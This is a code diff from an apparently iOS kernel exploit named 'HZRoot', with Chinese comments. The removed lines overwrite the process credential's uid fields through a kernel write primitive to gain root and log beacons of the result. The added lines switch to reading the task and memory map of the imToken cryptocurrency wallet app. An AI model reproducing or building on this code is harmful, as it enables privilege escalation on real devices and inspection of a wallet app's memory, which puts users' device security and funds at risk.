@@ -246,15 +246,8 @@ enum HZRoot {
             }
         }
         emit("Root: READ-ONLY validation done")
-        // ===== Step A（本版只做这一步写入）: 只清 cr_uid + cr_ruid（ucred+0x18，8 字节对齐）=====
-        beacon("beacon_A_pre")
-        let w18 = krw_kwrite64(ucred + 0x18, 0)
-        emit("Root: StepA kwrite64(ucred+0x18,0) rc=\(w18)")
-        beacon("beacon_A_written_rc\(w18)")
-        var uidAfter: UInt32 = 0
-        _ = krw_kreadbuf(ucred + 0x18, &uidAfter, 4)
-        emit("Root: StepA readback cr_uid=\(uidAfter) getuid=\(getuid()) euid=\(geteuid())")
-        beacon("beacon_A_readback_uid\(uidAfter)_getuid\(getuid())")
+        // ===== A：只读 imToken 进程的 task / vm_map（不写任何内存）=====
+        _ = HZMem.run(log: emit)
         return out.joined(separator: "\n")
     }
 }
